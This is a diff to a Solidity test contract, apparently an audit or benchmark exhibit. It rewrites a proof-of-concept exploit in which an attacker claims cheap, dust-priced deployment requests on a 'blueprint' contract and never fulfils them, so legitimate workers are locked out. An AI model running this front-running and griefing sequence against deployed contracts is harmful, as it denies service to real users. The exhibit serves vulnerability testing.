@@ -2,73 +2,49 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_108_L10_r1 is ExhibitHarness {
-    uint256 private constant PK = 0xA11CE;
-    string private constant SERVER_URL = "app.crestal.network";
+    address internal constant ATTACKER = address(0xBEEF);
+    address internal constant LEGIT_WORKER = address(0xCAFE);
+    address internal constant USER = address(0x1234);
 
-    function _signAndCreate(
-        bytes32 pid,
-        string memory proposal,
-        uint256 tokenId,
-        address relayer
-    ) private returns (bytes32 requestID) {
-        address signer = vm.addr(PK);
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, SERVER_URL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+    function _createDustRequest(bytes32 pid, string memory proposal) internal returns (bytes32 req) {
+        vm.prank(USER);
+        req = blueprint.createAgentWithToken(pid, proposal, address(0), "https://example.com", address(mockToken));
+    }
 
-        vm.prank(relayer);
-        requestID = blueprint.createAgentWithSigWithNFT(
-            pid, proposal, address(0), SERVER_URL, sig, tokenId
-        );
+    function _claimData(bytes32 pid, bytes32 req) internal pure returns (bytes memory) {
+        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _impact("cond_front_run", 1);
 
-        address signer = vm.addr(PK);
-        address attacker = address(0xBEEF);
-        address legitWorker = address(0xCAFE);
+        // Admin configures a dust-priced payment token.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1);
 
-        _victim(signer);
-        _attacker(attacker);
-        _protocol(address(blueprint));
+        mockToken.mint(USER, 1000);
+        vm.prank(USER);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(signer, 1);
-        nft.mint(signer, 2);
+        // Baseline: a fresh dust-paid request is claimable by a legitimate worker.
+        bytes32 pid1 = bytes32(uint256(0x1001));
+        bytes32 req1 = _createDustRequest(pid1, "proposal-one");
+        vm.prank(LEGIT_WORKER);
+        bool okBefore = _probe("legitClaim", address(blueprint), _claimData(pid1, req1));
+        assertTrue(okBefore, "baseline claim failed");
 
-        bytes32 pid1 = keccak256("proj1");
-        bytes32 pid2 = keccak256("proj2");
-
-        bytes32 req1 = _signAndCreate(pid1, "proposal1", 1, address(0x1234));
-
-        vm.prank(legitWorker);
-        bool okBefore = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
-        );
-        assertTrue(okBefore, "legit worker could not claim before attack");
-
-        bytes32 req2 = _signAndCreate(pid2, "proposal2", 2, attacker);
-
-        vm.prank(attacker);
+        // Attack: malicious worker claims a fresh dust-paid request and never submits proof.
+        bytes32 pid2 = bytes32(uint256(0x1002));
+        bytes32 req2 = _createDustRequest(pid2, "proposal-two");
+        vm.prank(ATTACKER);
         blueprint.submitDeploymentRequest(pid2, req2);
 
-        (, address boundWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(boundWorker, attacker, "attacker not bound to request");
-
-        vm.prank(legitWorker);
-        bool okAfter = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
-        );
-        assertFalse(okAfter, "operation still works");
+        // Legitimate worker can no longer claim the fresh request.
+        vm.prank(LEGIT_WORKER);
+        bool okAfter = _probe("legitClaim", address(blueprint), _claimData(pid2, req2));
+        assertFalse(okAfter, "legit worker still able to claim locked request");
     }
 }
